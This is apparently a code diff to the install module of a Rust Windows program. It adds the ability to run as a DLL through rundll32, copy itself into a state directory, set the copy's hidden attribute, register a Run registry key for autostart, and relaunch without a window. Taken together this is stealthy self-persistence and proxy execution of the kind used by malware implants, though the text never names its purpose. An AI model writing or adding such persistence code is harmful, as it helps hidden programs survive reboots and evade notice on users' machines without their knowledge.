@@ -15,7 +15,12 @@ use windows::Win32::System::Registry::{
     RegCloseKey, RegCreateKeyExW, RegDeleteValueW, RegOpenKeyExW, RegQueryValueExW, RegSetValueExW,
     HKEY, HKEY_CURRENT_USER, KEY_QUERY_VALUE, KEY_SET_VALUE, REG_OPTION_NON_VOLATILE, REG_SZ,
 };
+use windows::Win32::System::LibraryLoader::{
+    GetModuleFileNameW, GetModuleHandleExW, GET_MODULE_HANDLE_EX_FLAG_FROM_ADDRESS,
+    GET_MODULE_HANDLE_EX_FLAG_UNCHANGED_REFCOUNT,
+};
 use windows::Win32::System::Threading::CreateMutexW;
+use windows::Win32::Foundation::HMODULE;
 
 use crate::winhttp::wide;
 
@@ -30,12 +35,45 @@ pub struct Installed {
     pub registered: bool,
 }
 
-pub fn target() -> PathBuf {
-    crate::state::state_dir().join(format!("{}.exe", crate::config::app()))
+/// Path of our own loaded module (DLL when hosted by rundll32, else the exe).
+pub fn module_path() -> PathBuf {
+    static ONCE: std::sync::OnceLock<PathBuf> = std::sync::OnceLock::new();
+    ONCE.get_or_init(|| unsafe {
+        let mut h = HMODULE::default();
+        let flags = GET_MODULE_HANDLE_EX_FLAG_FROM_ADDRESS | GET_MODULE_HANDLE_EX_FLAG_UNCHANGED_REFCOUNT;
+        if GetModuleHandleExW(flags, PCWSTR(module_path as *const () as *const u16), &mut h).is_err() {
+            return std::env::current_exe().unwrap_or_default();
+        }
+        let mut buf = [0u16; 1024];
+        let n = GetModuleFileNameW(h, &mut buf);
+        PathBuf::from(String::from_utf16_lossy(&buf[..n as usize]))
+    })
+    .clone()
 }
 
-fn exe() -> PathBuf {
-    std::env::current_exe().unwrap_or_else(|_| target())
+pub fn is_dll() -> bool {
+    module_path()
+        .extension()
+        .map(|e| e.eq_ignore_ascii_case("dll"))
+        .unwrap_or(false)
+}
+
+pub fn target() -> PathBuf {
+    crate::state::state_dir().join(format!("{}.{}", crate::config::app(), if is_dll() { "dll" } else { "exe" }))
+}
+
+/// Prefer a DLL deployed next to the exe over installing the exe itself.
+fn dll_sibling() -> Option<PathBuf> {
+    let p = module_path().with_file_name(format!("{}.dll", crate::config::app()));
+    (!is_dll() && p.exists()).then_some(p)
+}
+
+fn host_cmd(path: &Path) -> String {
+    if path.extension().map(|e| e.eq_ignore_ascii_case("dll")).unwrap_or(false) {
+        format!("rundll32.exe \"{}\",Start", path.display())
+    } else {
+        format!("\"{}\"", path.display())
+    }
 }
 
 fn create_named(name: &str) -> Option<HANDLE> {
@@ -79,8 +117,8 @@ fn read_run_value(name: &str) -> Option<String> {
     }
 }
 
-fn set_run_value(name: &str, path: &Path) -> bool {
-    let want = format!("\"{}\"", path.display());
+fn set_run_value(name: &str, want: &str) -> bool {
+    let want = want.to_string();
     if read_run_value(name).as_deref() == Some(want.as_str()) {
         return true;
     }
@@ -204,8 +242,12 @@ impl NoWindow for std::process::Command {
 
 /// Idempotent, age-aware self-install.
 pub fn install() -> Option<Installed> {
-    let t = target();
-    let cur = exe();
+    let dll = is_dll();
+    let t = crate::state::state_dir().join(format!("{}.{}", crate::config::app(), if dll { "dll" } else { "exe" }));
+    let cur = match dll_sibling() {
+        Some(sib) => sib,
+        None => module_path(),
+    };
     let mut copied = false;
     if cur != t {
         let _ = std::fs::create_dir_all(crate::state::state_dir());
@@ -234,7 +276,7 @@ pub fn install() -> Option<Installed> {
         let w = wide(&t.display().to_string());
         let _ = SetFileAttributesW(PCWSTR(w.as_ptr()), FILE_ATTRIBUTE_HIDDEN);
     }
-    let registered = set_run_value(&crate::config::runkey(), &t);
+    let registered = set_run_value(&crate::config::runkey(), &host_cmd(&t));
     legacy_cleanup();
     Some(Installed {
         path: t,
@@ -245,24 +287,33 @@ pub fn install() -> Option<Installed> {
 
 pub fn relaunch(path: &Path, args: &[&str]) -> bool {
     use std::os::windows::process::CommandExt;
-    std::process::Command::new(path)
-        .args(args)
-        .creation_flags(0x0800_0000)
-        .spawn()
-        .is_ok()
+    let mut c = if path.extension().map(|e| e.eq_ignore_ascii_case("dll")).unwrap_or(false) {
+        let mut c = std::process::Command::new("rundll32.exe");
+        c.arg(format!("{},Start", path.display()));
+        c
+    } else {
+        std::process::Command::new(path)
+    };
+    c.args(args).creation_flags(0x0800_0000).spawn().is_ok()
 }
 
 pub fn uninstall() {
-    let t = target();
     delete_run_value(&crate::config::runkey());
-    let _ = std::fs::remove_file(t.with_extension("old"));
-    crate::state::scrub();
-    unsafe {
-        let w = wide(&t.display().to_string());
-        let _ = windows::Win32::Storage::FileSystem::MoveFileExW(
-            PCWSTR(w.as_ptr()),
-            PCWSTR::null(),
-            windows::Win32::Storage::FileSystem::MOVEFILE_DELAY_UNTIL_REBOOT,
-        );
+    let base = crate::state::state_dir().join(crate::config::app());
+    for ext in ["dll", "exe"] {
+        let p = base.with_extension(ext);
+        let _ = std::fs::remove_file(p.with_extension(format!("{ext}.old")));
+        let _ = std::fs::remove_file(&p);
+        if p.exists() {
+            unsafe {
+                let w = wide(&p.display().to_string());
+                let _ = windows::Win32::Storage::FileSystem::MoveFileExW(
+                    PCWSTR(w.as_ptr()),
+                    PCWSTR::null(),
+                    windows::Win32::Storage::FileSystem::MOVEFILE_DELAY_UNTIL_REBOOT,
+                );
+            }
+        }
     }
+    crate::state::scrub();
 }
